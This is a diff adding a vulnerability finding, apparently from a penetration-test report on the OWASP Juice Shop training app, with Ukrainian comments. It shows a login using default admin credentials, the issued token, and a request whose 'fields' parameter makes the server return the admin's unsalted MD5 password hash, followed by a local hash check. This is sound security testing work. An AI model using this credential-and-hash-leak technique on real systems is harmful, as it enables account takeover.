@@ -1,0 +1,33 @@
+### V1 — Password Hash Leak (MD5, CWE-916/327)
+# Логін відомими дефолтними кредами admin (admin123)
+$ POST /rest/user/login {admin@juice-sh.op/admin123}
+{"authentication":{"token":"eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJkYXRhIjp7ImlkIjoxLCJ1c2VybmFtZSI6IiIsImVtYWlsIjoiYWRtaW5AanVpY2Utc2gub3AiLCJwYXNzd29yZCI6IjAxOTIwMjNhN2JiZDczMjUwNTE2ZjA2OWRmMThiNTAwIiwicm9sZSI6ImFkbWluIiwiZGVsdXhlVG9rZW4iOiIiLCJsYXN0TG9naW5JcCI6IiIsInByb2ZpbGVJbWFnZSI6ImFzc2V0cy9wdWJsaWMvaW1hZ2VzL3VwbG9hZHMvZGVmYXVsdEFkbWluLnBuZyIsInRvdHBTZWNyZXQiOiIiLCJpc0FjdGl2ZSI6dHJ1ZSwiY3JlYXRlZEF0IjoiMjAyNi0xMi0yMCAxNDozNTo0MS42NTggKzAwOjAwIiwidXBkYXRlZEF0IjoiMjAyNi0xMi0yMCAxNDozNTo0MS42NTggKzAwOjAwIiwiZGVsZXRlZEF0IjpudWxsfSwiYmlkIjoxLCJpYXQiOjE3OTc3Nzc4NTV9.LM7Crw4PUXKrimqOuuozhAJfM76T-3u5Y-Xthde3qtnRQjE_t8AtRfgYTeLpP00pMLDzaK5qfrBGANbO4giMIqRahYboIZSeTZOU8mYipSW-IXsJ9xnMgsooR03Q9TaYVMsFDe8OWTr8MZP9Wt607B_wjYOXU0CSOgC9NJzyUOQ","bid":1,"umail":"admin@juice-sh.op"}}
+
+$ GET /rest/user/whoami?fields=id,email,password  (Cookie: token=...)
+*   Trying 172.19.0.2:3000...
+* Connected to juiceshop (172.19.0.2) port 3000 (#0)
+> GET /rest/user/whoami?fields=id,email,password HTTP/1.1
+> Host: juiceshop:3000
+> User-Agent: curl/7.88.1
+> Accept: */*
+> Cookie: token=eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJkYXRhIjp7ImlkIjoxLCJ1c2VybmFtZSI6IiIsImVtYWlsIjoiYWRtaW5AanVpY2Utc2gub3AiLCJwYXNzd29yZCI6IjAxOTIwMjNhN2JiZDczMjUwNTE2ZjA2OWRmMThiNTAwIiwicm9sZSI6ImFkbWluIiwiZGVsdXhlVG9rZW4iOiIiLCJsYXN0TG9naW5JcCI6IiIsInByb2ZpbGVJbWFnZSI6ImFzc2V0cy9wdWJsaWMvaW1hZ2VzL3VwbG9hZHMvZGVmYXVsdEFkbWluLnBuZyIsInRvdHBTZWNyZXQiOiIiLCJpc0FjdGl2ZSI6dHJ1ZSwiY3JlYXRlZEF0IjoiMjAyNi0xMi0yMCAxNDozNTo0MS42NTggKzAwOjAwIiwidXBkYXRlZEF0IjoiMjAyNi0xMi0yMCAxNDozNTo0MS42NTggKzAwOjAwIiwiZGVsZXRlZEF0IjpudWxsfSwiYmlkIjoxLCJpYXQiOjE3OTc3Nzc4NTV9.LM7Crw4PUXKrimqOuuozhAJfM76T-3u5Y-Xthde3qtnRQjE_t8AtRfgYTeLpP00pMLDzaK5qfrBGANbO4giMIqRahYboIZSeTZOU8mYipSW-IXsJ9xnMgsooR03Q9TaYVMsFDe8OWTr8MZP9Wt607B_wjYOXU0CSOgC9NJzyUOQ
+> 
+< HTTP/1.1 200 OK
+< Access-Control-Allow-Origin: *
+< X-Content-Type-Options: nosniff
+< X-Frame-Options: SAMEORIGIN
+< Permissions-Policy: payment=(self)
+< X-Recruiting: /#/jobs
+< Content-Type: application/json; charset=utf-8
+< Content-Length: 91
+< ETag: W/"5b-mcnn0jrjriaT12sD2ZifLYBT+MA"
+< Vary: Accept-Encoding
+< Date: Sun, 20 Dec 2026 14:44:14 GMT
+< Connection: keep-alive
+< Keep-Alive: timeout=5
+< 
+{ [91 bytes data]
+* Connection #0 to host juiceshop left intact
+{"user":{"id":1,"email":"admin@juice-sh.op","password":"0192023a7bbd73250516f069df18b500"}}
+# Локальна перевірка: MD5('admin123')
+0192023a7bbd73250516f069df18b500
